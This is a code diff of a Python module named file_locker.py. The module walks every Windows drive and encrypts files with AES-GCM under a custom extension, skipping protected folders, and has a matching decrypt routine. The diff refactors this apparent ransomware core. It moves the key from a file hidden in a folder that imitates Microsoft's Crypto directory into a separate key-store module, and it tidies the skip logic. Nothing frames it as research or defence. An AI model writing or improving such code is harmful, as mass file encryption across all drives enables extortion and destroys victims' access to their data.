@@ -1,42 +1,40 @@
 # file_locker.py
-import os, hashlib, secrets, threading, time, string
+import os
+import hashlib
+import threading
+import time
+import string
 from cryptography.hazmat.primitives.ciphers.aead import AESGCM
-from config import LOCKER_CODE, LOCKER_EXT, LOCKER_SKIP_DIRS, LOCKER_PROTECTED, LOCAL
+from config import LOCKER_EXT, LOCKER_SKIP_DIRS, LOCKER_PROTECTED
+import key_store
 
-KEY_FILE = os.path.join(LOCAL, "Microsoft", "Crypto", "locker.key")
 NONCE_SIZE = 12
 MAX_SIZE = 512 * 1024 * 1024
 
 _lock = threading.Lock()
 
-def _load_or_create_key() -> bytes:
-    os.makedirs(os.path.dirname(KEY_FILE), exist_ok=True)
-    if os.path.exists(KEY_FILE):
-        try:
-            blob = open(KEY_FILE, "rb").read()
-            if len(blob) >= 32:
-                return blob[:32]
-        except Exception:
-            pass
-    # ключ = sha256(код) + соль 32 байта
-    key = hashlib.sha256(LOCKER_CODE.encode()).digest()
-    salt = secrets.token_bytes(32)
-    with open(KEY_FILE, "wb") as f:
-        f.write(key + salt)
-    return key
+
+def _key() -> bytes:
+    k = key_store.get_key()
+    if k and len(k) == 32:
+        return k
+    return b""
+
 
 def _drives():
     return [f"{d}:\\" for d in string.ascii_uppercase if os.path.exists(f"{d}:\\")]
+
 
 def _skip(path: str) -> bool:
     parts = path.lower().replace("\\", "/").split("/")
     if any(p in LOCKER_SKIP_DIRS for p in parts):
         return True
-    if os.path.basename(path).lower() in LOCKER_PROTECTED:
+    if os.path.basename(path).lower() in {p.lower() for p in LOCKER_PROTECTED}:
         return True
     if path.lower().endswith(LOCKER_EXT):
         return True
     return False
+
 
 def _encrypt_one(path: str, aes: AESGCM) -> bool:
     try:
@@ -57,6 +55,7 @@ def _encrypt_one(path: str, aes: AESGCM) -> bool:
     except Exception:
         return False
 
+
 def _decrypt_one(path: str, aes: AESGCM) -> bool:
     try:
         if not path.lower().endswith(LOCKER_EXT):
@@ -73,9 +72,12 @@ def _decrypt_one(path: str, aes: AESGCM) -> bool:
     except Exception:
         return False
 
+
 def encrypt_all() -> int:
-    key = _load_or_create_key()
-    aes = AESGCM(key)
+    k = _key()
+    if not k:
+        return 0
+    aes = AESGCM(k)
     count = 0
     for drv in _drives():
         for root, dirs, files in os.walk(drv, topdown=True):
@@ -86,9 +88,12 @@ def encrypt_all() -> int:
                     count += 1
     return count
 
+
 def decrypt_all() -> int:
-    key = _load_or_create_key()
-    aes = AESGCM(key)
+    k = _key()
+    if not k:
+        return 0
+    aes = AESGCM(k)
     count = 0
     for drv in _drives():
         for root, dirs, files in os.walk(drv, topdown=True):
